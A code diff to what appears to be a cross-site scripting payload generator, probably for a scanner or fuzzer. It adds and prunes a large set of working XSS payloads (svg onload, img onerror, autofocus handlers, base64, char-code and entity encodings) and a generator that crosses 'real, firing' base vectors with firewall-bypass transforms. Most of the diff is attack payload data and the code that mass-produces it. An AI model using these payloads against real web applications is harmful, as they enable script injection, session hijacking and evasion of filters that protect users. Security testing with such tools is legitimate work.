@@ -52,7 +52,6 @@ def _load(name):
 CURATED = {
     "html": [
         ("script", "<script>alert('__M__')</script>"),
-        ("script-nested", "<scr<script>ipt>alert('__M__')</script>"),
         ("script-cdata", "<script><![CDATA[alert('__M__')]]></script>"),
         ("svg-onload", "<svg onload=alert('__M__')>"),
         ("svg-slash", "<svg/onload=alert('__M__')>"),
@@ -221,36 +220,31 @@ CURATED = {
     ],
     "waf": [
         ("case", "<ScRiPt>alert('__M__')</ScRiPt>"),
-        ("nested", "<scr<script>ipt>alert('__M__')</script>"),
         ("slash", "<svg/onload=alert('__M__')>"),
+        ("slash-boolean", "<svg/onload=alert('__M__')//>"),
         ("concat", "<img src=x onerror=\"window['ale'+'rt']('__M__')\">"),
         ("charcode", "<img src=x onerror=eval(String.fromCharCode(__FCC__))>"),
         ("base64", "<svg onload=eval(atob('__B64__'))>"),
         ("unicode", "<img src=x onerror=\\u0061lert('__M__')>"),
         ("top", "<img src=x onerror=top['ale'+'rt']('__M__')>"),
         ("fromcharcode-script", "<script>eval(String.fromCharCode(__FCC__))</script>"),
-        ("comment-tag", "<scr<!---->ipt>alert('__M__')</scr<!---->ipt>"),
-        ("comment-attr", "<img src=x on/**/error=alert('__M__')>"),
-        ("slash-attr", "<img/src=x/onerror=alert('__M__')>"),
         ("tab-attr", "<img\tsrc=x\tonerror=alert('__M__')>"),
         ("newline-attr", "<img\nsrc=x\nonerror=alert('__M__')>"),
         ("cr-attr", "<img\rsrc=x\ronerror=alert('__M__')>"),
         ("formfeed-attr", "<img\fsrc=x\fonerror=alert('__M__')>"),
         ("null-attr", "<img src=x onerror=alert('__M__')%00>"),
         ("vt-event", "<img src=x onerror\x0b=alert('__M__')>"),
-        ("entity-lt", "&lt;script&gt;alert('__M__')&lt;/script&gt;"),
         ("entity-call", "<svg onload=&#97;&#108;&#101;&#114;&#116;('__M__')>"),
         ("hex-entity-call", "<svg onload=&#x61;&#x6c;&#x65;&#x72;&#x74;('__M__')>"),
         ("no-semicolon-entity", "<svg onload=&#97&#108&#101&#114&#116('__M__')>"),
+        ("svg-animate-begin", "<svg><animate onbegin=alert('__M__') attributeName=x dur=1s>"),
+        ("cv-hidden", "<xss style=display:block;content-visibility:auto oncontentvisibilityautostatechange=alert('__M__')>"),
         ("backtick", "<img src=x onerror=eval(`alert('__M__')`)>"),
         ("parenless", "<svg onload=alert`__M__`>"),
         ("throw-onerror", "<script>onerror=alert;throw '__M__'</script>"),
         ("constructor", "<img src=x onerror=constructor.constructor('alert(\"__M__\")')()>"),
         ("settimeout", "<img src=x onerror=setTimeout('alert(\"__M__\")',0)>"),
         ("template-literal", "<svg onload=alert`__M__`>"),
-        ("utf7-data", "<iframe src=\"data:text/html;charset=utf-7,+ADw-script+AD4-alert('__M__')+ADw-/script+AD4-\"></iframe>"),
-        ("unicode-fullwidth", "\uff1cscript/src=//x.invalid/x.js\uff1e"),
-        ("jsfuck-call", "<script>[][(![]+[])[+[]]+(![]+[])[!+[]+!+[]]+(![]+[])[+!+[]]+(!![]+[])[+[]]][([][(![]+[])[+[]]+(![]+[])[!+[]+!+[]]+(![]+[])[+!+[]]+(!![]+[])[+[]]]+[])[!+[]+!+[]+!+[]]+(!![]+[][(![]+[])[+[]]+(![]+[])[!+[]+!+[]]+(![]+[])[+!+[]]+(!![]+[])[+[]]])[+!+[]+[+[]]]+(!![]+[])[+!+[]]]((![]+[])[+!+[]]+(![]+[])[!+[]+!+[]]+(!![]+[])[!+[]+!+[]+!+[]]+(!![]+[])[+!+[]]+(!![]+[])[+[]])()</script>"),
     ],
     "polyglot": [
         ("universal-0xsobky", "jaVasCript:/*-/*`/*\\`/*'/*\"/**/(/* */oNcliCk=alert('__M__') )//%0D%0A%0D%0A//</stYle/</titLe/</teXtarEa/</scRipt/--!>\\x3csVg/<sVg/oNloAd=alert('__M__')//>\\x3e"),
@@ -701,6 +695,21 @@ def _noquote(p, wrapper):
     return _CANARY_QUOTED.sub(lambda m: wrapper % m.group(2), p)
 
 
+_JS_CALL_RE = re.compile(
+    r"\b(alert|confirm|prompt|print|eval|atob|Function|setTimeout)"
+    r"(?=\s*\()")
+
+
+def _js_comment(p):
+    """Insert JS block comments inside JS calls (never inside HTML tag names).
+
+    HTML has no comment syntax inside a tag/attribute name, so `<scr<!---->ipt>`
+    and `on/**/error=` never execute. Comments inside JS expressions such as
+    `alert/**/(1)` are real parser no-ops and keep the payload executable.
+    """
+    return _JS_CALL_RE.sub(lambda m: m.group(1) + "/**/", p)
+
+
 ENCODERS = {
     "lt-url": lambda p: p.replace("<", "%3C"),
     "lt-url2": lambda p: p.replace("<", "%253C"),
@@ -729,10 +738,8 @@ ENCODERS = {
         "javascript", "\\u006aavascript").replace("<", "\\u003c").replace(">", "\\u003e"),
     "css-escape": _css_escape,
     "mixed": lambda p: "".join(ch.swapcase() if ch.isalpha() else ch for ch in p),
-    "comment": lambda p: (p.replace("<script", "<scr<!---->ipt")
-                           .replace("<svg", "<s<!---->vg")
-                           .replace("<img", "<i<!---->mg")),
-    "comment-attr": lambda p: p.replace("=", "/**/=").replace(" ", "/**/"),
+    "comment": _js_comment,
+    "comment-attr": lambda p: _js_comment(p) if p != _js_comment(p) else p.replace(" ", "\t"),
     "tab": lambda p: p.replace(" ", "\t"),
     "newline": lambda p: p.replace(" ", "\n"),
     "cr": lambda p: p.replace(" ", "\r"),
@@ -1110,6 +1117,132 @@ _RCDATA_CLOSERS = [
 ]
 
 
+# Base vectors for the WAF/firewall cross-product. Every entry actually fires
+# in a plain HTML context (auto-triggering attribute such as `src=x`, `open`
+# or `autofocus` included) so the generated matrix is usable against a filter
+# instead of spraying impossible tag/event pairs.
+_WAF_BASE_VECTORS = [
+    "<svg onload=alert('__M__')>",
+    "<img src=x onerror=alert('__M__')>",
+    "<body onload=alert('__M__')>",
+    "<details open ontoggle=alert('__M__')>",
+    "<input autofocus onfocus=alert('__M__')>",
+    "<select autofocus onfocus=alert('__M__')>",
+    "<textarea autofocus onfocus=alert('__M__')>",
+    "<button autofocus onfocus=alert('__M__')>",
+    "<a autofocus onfocus=alert('__M__')>x</a>",
+    "<video src=x onerror=alert('__M__')>",
+    "<audio src=x onerror=alert('__M__')>",
+    "<object data=x onerror=alert('__M__')>",
+    "<svg><animate onbegin=alert('__M__') attributeName=x dur=1s>",
+    "<xss style=display:block;content-visibility:auto oncontentvisibilityautostatechange=alert('__M__')>",
+    "<img src=x onerror=alert('__M__') style=display:block>",
+    "<div style=display:block onclick=alert('__M__')>x</div>",
+    "<svg onload=confirm('__M__')>",
+    "<script>alert('__M__')</script>",
+    "<script>onerror=alert;throw '__M__'</script>",
+    "<script>eval(String.fromCharCode(__FCC__))</script>",
+    "<svg onload=eval(atob('__B64__'))>",
+    "<svg onload=alert`__M__`>",
+    "<img src=x onerror=window['ale'+'rt']('__M__')>",
+    "<input autofocus onfocusin=alert('__M__')>",
+    "<video><source onerror=alert('__M__')></video>",
+    "<svg onload=top['alert']('__M__')>",
+    "<body onpageshow=alert('__M__')>",
+    "<img src=x onerror=alert`__M__`>",
+    "<img src=x onerror=top['ale'+'rt']('__M__')>",
+    "<svg/onload=alert('__M__')>",
+    "<img src=x onerror=(alert)('__M__')>",
+    "<img src=x onerror=(0,alert)('__M__')>",
+    "<img src=x onerror=window.alert('__M__')>",
+    "<img src=x onerror=self.alert('__M__')>",
+    "<img src=x onerror=globalThis.alert('__M__')>",
+    "<img src=x onerror=alert.apply(null,['__M__'])>",
+    "<img src=x onerror=alert.call(null,'__M__')>",
+    "<img src=x onerror=setTimeout('alert(\"__M__\")',0)>",
+    "<img src=x onerror=confirm('__M__')>",
+    "<img src=x onerror=prompt('__M__')>",
+    "<svg onload=alert('__M__')//>",
+    "<img src=x onerror=alert('__M__')//>",
+    "<textarea autofocus onfocus=alert('__M__')></textarea>",
+    "<select autofocus onfocus=alert('__M__')></select>",
+    "<button autofocus onfocus=alert('__M__')>x</button>",
+    "<body onload=alert('__M__')></body>",
+]
+
+_WAF_CALL = "alert('__M__')"
+
+
+def _waf_case(p):
+    parts = re.split(r"('[^']*'|\"[^\"]*\"|`[^`]*`)", p)
+    for i in range(0, len(parts), 2):
+        seg = re.sub(r"(</?)([a-zA-Z][a-zA-Z0-9-]*)",
+                     lambda m: m.group(1) + "".join(
+                         c.swapcase() if j % 2 else c for j, c in
+                         enumerate(m.group(2))), parts[i])
+        seg = re.sub(r"\b([a-zA-Z][a-zA-Z0-9_-]*)(\s*=)",
+                     lambda m: "".join(
+                         c.swapcase() if j % 2 else c for j, c in
+                         enumerate(m.group(1))) + m.group(2), seg)
+        parts[i] = seg
+    return "".join(parts)
+
+
+def _waf_slash(p):
+    return re.sub(r"(<[a-zA-Z][a-zA-Z0-9]*)\s+", r"\1/", p, count=1)
+
+
+def _waf_ws(sep):
+    return lambda p: p.replace(" ", sep)
+
+
+def _waf_concat(p):
+    return p.replace(_WAF_CALL, "window['ale'+'rt']('__M__')")
+
+
+def _waf_b64(p):
+    return p.replace(_WAF_CALL, "eval(atob('__B64__'))")
+
+
+def _waf_fcc(p):
+    return p.replace(_WAF_CALL, "eval(String.fromCharCode(__FCC__))")
+
+
+def _waf_entity(p):
+    if "<script" in p.lower():
+        return p
+    return p.replace("alert(", "&#97;&#108;&#101;&#114;&#116;(")
+
+
+_WAF_TEMPLATES = [
+    ("case", _waf_case),
+    ("slash", _waf_slash),
+    ("tab", _waf_ws("\t")),
+    ("nl", _waf_ws("\n")),
+    ("cr", _waf_ws("\r")),
+    ("ff", _waf_ws("\f")),
+    ("concat", _waf_concat),
+    ("b64", _waf_b64),
+    ("fcc", _waf_fcc),
+    ("entity", _waf_entity),
+]
+
+
+def _gen_waf_variants():
+    out = []
+    for base in _WAF_BASE_VECTORS:
+        for tname, fn in _WAF_TEMPLATES:
+            try:
+                v = fn(base)
+            except Exception:
+                continue
+            if not v or v == base:
+                continue
+            out.append(("bulk:waf-%s" % tname, v))
+        out.append(("bulk:waf-base", base))
+    return out
+
+
 def _gen_bulk():
     out = {"attr_dq": [], "attr_sq": [], "attr_unquoted": [], "script": [],
            "url": [], "css": [], "comment": [], "svg": [], "mxss": [],
@@ -1192,8 +1325,7 @@ def _gen_bulk():
               "<script src=\"data:,alert('__M__')\">/</script>",
               "<iframe srcdoc=\"<script>alert('__M__')</script>\">",
               "<form><button formaction=javascript:alert('__M__')>x",
-              "<svg><a><animate attributeName=href values=javascript:alert('__M__') /></a></svg>",
-              "<input autofocus onfocus=alert('__M__')>",
+                        "<input autofocus onfocus=alert('__M__')>",
               "<details open ontoggle=alert('__M__')>"):
         out["csp"].append(("bulk:csp-inline", t))
 
@@ -1299,17 +1431,11 @@ def _gen_bulk():
             for ev in _ATTR_EVENTS[:2]:
                 out["rcdata"].append(("bulk:rc", closer + "<%s %s=alert('__M__')>" % (tag, ev)))
 
-    # WAF / firewall variants
-    for tag in _ATTR_TAGS[:25]:
-        for ev in _ATTR_EVENTS[:12]:
-            out["waf"].append(("bulk:waf", "<%s %s=alert('__M__')>" % (tag, ev)))
-            out["waf"].append(("bulk:waf-slash", "<%s/%s=alert('__M__')>" % (tag, ev)))
-            out["waf"].append(("bulk:waf-tab", "<%s\t%s=alert('__M__')>" % (tag, ev)))
-            out["waf"].append(("bulk:waf-nl", "<%s\n%s=alert('__M__')>" % (tag, ev)))
-            out["waf"].append(("bulk:waf-comment", "<%s %s/**/=alert('__M__')>" % (tag, ev)))
-            out["waf"].append(("bulk:waf-concat", "<%s %s=window['ale'+'rt']('__M__')>" % (tag, ev)))
-            out["waf"].append(("bulk:waf-b64", "<%s %s=eval(atob('__B64__'))>" % (tag, ev)))
-            out["waf"].append(("bulk:waf-fcc", "<%s %s=String.fromCharCode(__FCC__)>" % (tag, ev)))
+    # WAF / firewall variants: real, firing base vectors crossed with the
+    # bypass transforms above (case, slash, whitespace, concat, base64,
+    # charcode, entities). Dead templates such as `on/**/error=` and arbitrary
+    # tag/event pairs are intentionally not generated.
+    out["waf"].extend(_gen_waf_variants())
     out["firewall"] = list(out["waf"])
     return out
 
@@ -1330,9 +1456,9 @@ def _gen_gap_families():
             ("gap:poly-svg", "<SvG / onfake=\"x=54Ur0N\" oNlOaD=;1^(\\u0061\\u006c\\u0065\\u0072\\u0074)('__M__')^1//>"),
             ("gap:poly-svg-backtick", "<SvG / onfake=\"x=54Ur0N\" oNlOaD=;1^(\\u0061\\u006c\\u0065\\u0072\\u0074)`'__M__'`^1//>"),
             ("gap:poly-mixed", "<sVg/oNlOaD=alert('__M__')>"),
-            ("gap:poly-img", "<img/src=x/oNerror=alert('__M__')>"),
+            ("gap:poly-img", "<img src=x oNerror=alert('__M__')>"),
             ("gap:poly-a", "<a/href=javascript:alert('__M__')>x</a>"),
-            ("gap:poly-comment", "<scr<!---->ipt>alert('__M__')</scr<!---->ipt>"),
+            ("gap:poly-input", "<input/autofocus onfocus=alert('__M__')>"),
             ("gap:hpp-quote", "1'&__HPP__=alert('__M__')&'2"),
             ("gap:hpp-comment", "1'&__HPP__=alert('__M__')//"),
             ("gap:hpp-tag", "x&__HPP__=<svg onload=alert('__M__')>"),
@@ -1574,11 +1700,10 @@ def _b_tagcase(p):
 
 
 def _b_comment(p):
-    def fn(s):
-        return re.sub(r"<([a-zA-Z][a-zA-Z0-9]*)", lambda m: (
-            "<" + m.group(1)[:max(1, len(m.group(1)) // 2)] + "<!---->" +
-            m.group(1)[max(1, len(m.group(1)) // 2):]), s)
-    return _outside(p, fn)
+    """Comment between a JS callable name and its `(` (valid, executable)."""
+    return _outside(p, lambda s: re.sub(
+        r"\b(alert|confirm|prompt|print|eval|atob)\b(?=\s*\()",
+        lambda m: m.group(1) + "/**/", s))
 
 
 def _b_space(sep):
